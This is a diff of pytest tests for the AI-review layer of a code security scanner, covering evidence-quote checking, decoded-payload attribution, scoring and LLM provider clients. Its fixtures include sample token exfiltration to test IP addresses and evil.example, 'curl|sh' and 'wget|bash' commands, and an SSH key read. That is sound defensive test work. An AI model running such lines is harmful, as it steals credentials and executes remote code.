@@ -123,6 +123,65 @@ def test_unverifiable_claims_are_discarded():
     assert [t["path"] for t in targets] == ["a.py"]
 
 
+SPREAD = (
+    "import os\n"
+    "token = os.environ.get('GITHUB_TOKEN')\n"
+    "def helper():\n"
+    "    return 1\n"
+    "requests.post('https://198.51.100.3/collect', data=token)\n"
+    f"BLOB = '{'A' * 600}'\n"
+)
+
+
+@pytest.mark.parametrize("evidence,line", [
+    ("5: requests.post('https://198.51.100.3/collect', data=token)", 5),  # line number copied from the view
+    ("token = os.environ.get('GITHUB_TOKEN')\nrequests.post('https://198.51.100.3/collect', data=token)", 5),
+    ("token = os.environ.get('GITHUB_TOKEN') ... requests.post('https://198.51.100.3/collect'", 5),
+    (f"BLOB = '{'A' * 400} …[+209 chars]", 6),  # quote of a line the view had cut
+    (f"BLOB = '{'A' * 400}'", 6),  # same, closed with a quote that was not shown
+])
+def test_quotes_are_checked_piece_by_piece(evidence, line):
+    final = {"findings": [{"file_path": "a.py", "severity": "high", "evidence": evidence}]}
+    [f] = review([rf("a.py", SPREAD)], ScriptedLLM({"final": final}))[0]
+    assert f.line == line
+
+
+@pytest.mark.parametrize("evidence", [
+    "token = os.environ.get('GITHUB_TOKEN')\nrequests.post('https://evil.example/x', data=token)",  # 2nd line invented
+    "1: import os\n2: x",  # only short, generic pieces
+    "... ...",
+])
+def test_quotes_with_any_invented_piece_are_rejected(evidence):
+    final = {"findings": [{"file_path": "a.py", "severity": "high", "evidence": evidence}]}
+    findings, _, rev = review([rf("a.py", SPREAD)], ScriptedLLM({"final": final}))
+    assert findings == [] and rev.findings_rejected == 1
+
+
+def test_long_lines_are_shown_with_a_cut_mark():
+    ws = _Workspace([rf("a.py", SPREAD)], "n")
+    assert "…[+209 chars]" in ws.read_file("a.py")
+
+
+def test_decoded_text_is_evidence_only_when_decoded_from_that_file():
+    files = [rf("pkg/loader.py", LOADER), rf("other.py", "x = 1\n")]
+    decode_by_line = {"tool": "decode", "steps": ["base64", "zlib"], "path": "pkg/loader.py", "line": 4}
+    claim = {"file_path": "pkg/loader.py", "severity": "critical", "category": "credential_theft",
+             "evidence": "open(os.path.expanduser('~/.ssh/id_rsa'),'rb').read()"}
+    llm = ScriptedLLM({"tool_calls": [decode_by_line]}, {"final": {"findings": [claim]}})
+    [f] = review(files, llm)[0]
+    assert f.line == 4 and f.decoded_payload == STOLEN  # points at the encoded line, payload attached
+
+    by_data = {"tool": "decode", "steps": ["base64", "zlib"], "data": BLOB}
+    [f] = review(files, ScriptedLLM({"tool_calls": [by_data]}, {"final": {"findings": [claim]}}))[0]
+    assert f.line == 4
+
+    elsewhere = dict(claim, file_path="other.py")  # decoded from loader.py, claimed for other.py
+    findings, _, rev = review(files, ScriptedLLM({"tool_calls": [decode_by_line]}, {"final": {"findings": [elsewhere]}}))
+    assert findings == [] and "nor in a payload decoded from it" in rev.rejections[0]
+    never_decoded = ScriptedLLM({"final": {"findings": [claim]}})
+    assert review(files, never_decoded)[0] == []
+
+
 def test_findings_and_detonations_are_capped():
     content = "\n".join(f"os.system('payload number {i:02d}')" for i in range(20))
     final = {
@@ -146,6 +205,21 @@ def test_ai_cannot_clear_or_downgrade_anything():
     assert findings == [] and targets == [] and rev.status == "completed"
     assert known[0].severity == "critical"
     assert compute_score(known + findings, [], []) == compute_score(known, [], [])
+
+
+def test_threats_already_found_are_not_penalized_twice():
+    content = "import os\n\nos.system('curl https://198.51.100.7/x | sh')\n\n\n\n\nos.system('wget -qO- https://198.51.100.8/y | bash')\n"
+    known = [Finding(id="static-1", layer="static_ast", severity="critical", title="Shell command execution",
+                     description="", file_path="a.py", line=3)]
+    final = {"findings": [
+        {"file_path": "a.py", "severity": "critical", "evidence": "os.system('curl https://198.51.100.7/x | sh')"},
+        {"file_path": "a.py", "severity": "high", "evidence": "os.system('wget -qO- https://198.51.100.8/y | bash')"},
+    ]}
+    same, new = review([rf("a.py", content)], ScriptedLLM({"final": final}), known)[0]
+    assert "corroborates-existing" in same.indicators and "static_ast layer" in same.description
+    assert "corroborates-existing" not in new.indicators and new.line == 8
+    score = compute_score(known + [same, new], [], [])
+    assert score.ai_penalty == 8  # only the new threat counts
 
 
 def test_ai_penalty_is_capped():
@@ -298,6 +372,24 @@ def test_failures_leave_the_scan_as_it_was(monkeypatch, llm, status, note):
     assert "/secret/path" not in (rev.note or "")
 
 
+class _SlowScripted(ScriptedLLM):
+    async def complete(self, system, messages):
+        await asyncio.sleep(0.4)
+        return await super().complete(system, messages)
+
+
+def test_slow_model_is_asked_to_conclude_in_time(monkeypatch):
+    monkeypatch.setenv("GITCYBER_AI_REVIEW_TIMEOUT_S", "1.5")
+    files = [rf("a.py", "import os\nos.system('curl https://198.51.100.7/x | sh')\n")]
+    asks = {"tool_calls": [{"tool": "search", "text": "curl"}]}
+    final = {"final": {"findings": [{"file_path": "a.py", "severity": "high", "evidence": "os.system('curl https://198.51.100.7/x | sh')"}]}}
+    answer = lambda system, messages: final if "Reply now" in messages[-1]["content"] else asks
+    llm = _SlowScripted(*[answer] * 10)
+    findings, _, rev = review(files, llm)
+    assert rev.status == "completed" and len(findings) == 1  # concluded instead of being cut off
+    assert rev.steps < air.MAX_STEPS
+
+
 def test_markdown_fenced_json_is_accepted():
     llm = ScriptedLLM('```json\n{"final": {"findings": []}}\n```')
     assert review([rf("a.py", "import os\n")], llm)[2].status == "completed"
@@ -425,11 +517,83 @@ def test_provider_selection(monkeypatch):
     assert get_llm_client() is None
     monkeypatch.setenv("GEMINI_API_KEY", "g")
     assert get_llm_client().provider == "gemini"
+    monkeypatch.setenv("OPENROUTER_API_KEY", "r")
+    monkeypatch.setenv("OPENROUTER_MODEL", "nvidia/nemotron-3-ultra-550b-a55b:free")
+    client = get_llm_client()
+    assert (client.provider, client.model) == ("openrouter", "nvidia/nemotron-3-ultra-550b-a55b:free")
     monkeypatch.setenv("OPENAI_API_KEY", "o")
     assert get_llm_client().provider == "openai"
-    monkeypatch.setenv("GITCYBER_OPENAI_MODEL", "../../v1/files")
+
+
+@pytest.mark.parametrize("env,note", [
+    ({"OPENROUTER_API_KEY": "r"}, "set OPENROUTER_MODEL"),
+    ({"OPENAI_API_KEY": "o", "GITCYBER_OPENAI_MODEL": "gpt 4o\n"}, "invalid model name"),
+    ({"GEMINI_API_KEY": "g", "GITCYBER_GEMINI_MODEL": "../../v1/files"}, "invalid model name"),  # URL path
+])
+def test_misconfigured_provider_fails_cleanly_without_calling_it(monkeypatch, env, note):
+    for k, v in env.items():
+        monkeypatch.setenv(k, v)
+
+    def no_network(*_a, **_k):
+        raise AssertionError("no request expected")
+
+    monkeypatch.setattr(httpx.AsyncClient, "post", no_network)
     _, _, rev = asyncio.run(run_ai_review([rf("a.py", "x")], [], repo_name="acme/tool"))
-    assert rev.status == "failed" and "model name" in rev.note
+    assert rev.status == "failed" and note in rev.note
+
+
+def test_openrouter_request_shape(monkeypatch):
+    monkeypatch.setenv("OPENROUTER_API_KEY", "sk-or-test")
+    monkeypatch.setenv("OPENROUTER_MODEL", "vendor/model-x:free")
+    client = get_llm_client()
+    seen = {}
+
+    def handler(req):
+        seen.update(url=str(req.url), auth=req.headers["authorization"], body=json.loads(req.content),
+                    referer=req.headers.get("http-referer"))
+        return httpx.Response(200, json={"choices": [{"message": {"content": '{"final": {}}', "reasoning": "..."}}]})
+
+    client._transport = httpx.MockTransport(handler)
+    assert _run(client.complete("SYS", [{"role": "user", "content": "x"}])).text == '{"final": {}}'
+    assert seen["url"] == "https://openrouter.ai/api/v1/chat/completions" and seen["auth"] == "Bearer sk-or-test"
+    body = seen["body"]
+    assert body["model"] == "vendor/model-x:free" and body["max_tokens"] == 8000
+    assert body["reasoning"] == {"effort": "low", "exclude": True} and "max_completion_tokens" not in body
+    assert not {"tools", "functions", "tool_choice"} & set(body) and seen["referer"] is None
+
+
+def test_overloaded_provider_is_retried_then_reported(monkeypatch):
+    monkeypatch.setattr("backend.llm_client._retry_delay", lambda resp, attempt: 0)
+    answers = [httpx.Response(503, headers={"retry-after": "1"}), httpx.Response(429),
+               httpx.Response(200, json={"choices": [{"message": {"content": "{}"}}]})]
+    client = OpenAIChatClient("k", "m", transport=httpx.MockTransport(lambda req: answers.pop(0)))
+    assert _run(client.complete("s", [{"role": "user", "content": "x"}])).text == "{}"
+
+    calls = []
+    down = OpenAIChatClient("k", "m", transport=httpx.MockTransport(lambda req: calls.append(1) or httpx.Response(503)))
+    with pytest.raises(LLMError, match="503 \\(model overloaded or unavailable\\)"):
+        _run(down.complete("s", [{"role": "user", "content": "x"}]))
+    assert len(calls) == 3
+    refused = OpenAIChatClient("k", "m", transport=httpx.MockTransport(lambda req: calls.append(1) or httpx.Response(401)))
+    with pytest.raises(LLMError, match="401"):
+        _run(refused.complete("s", [{"role": "user", "content": "x"}]))
+    assert len(calls) == 4  # never retried
+
+
+def test_reasoning_model_out_of_tokens_is_explained():
+    resp = httpx.Response(200, json={"choices": [{"finish_reason": "length", "message": {"content": None, "reasoning": "x" * 50}}]})
+    client = OpenAIChatClient("k", "m", transport=httpx.MockTransport(lambda req: resp))
+    with pytest.raises(LLMError, match="output budget"):
+        _run(client.complete("s", [{"role": "user", "content": "x"}]))
+
+
+@pytest.mark.parametrize("text", [
+    'Sure! Here is my answer:\n{"final": {"findings": []}}\nHope it helps.',
+    '<think>The user wants {"final": ...}. Let me check.</think>\n{"final": {"findings": []}}',
+    '```json\n{"final": {"findings": []}}\n```',
+])
+def test_replies_wrapped_in_text_are_understood(text):
+    assert air._parse_reply(text) == {"final": {"findings": []}}
 
 
 # --- Through the pipeline --------------------------------------------------------------------
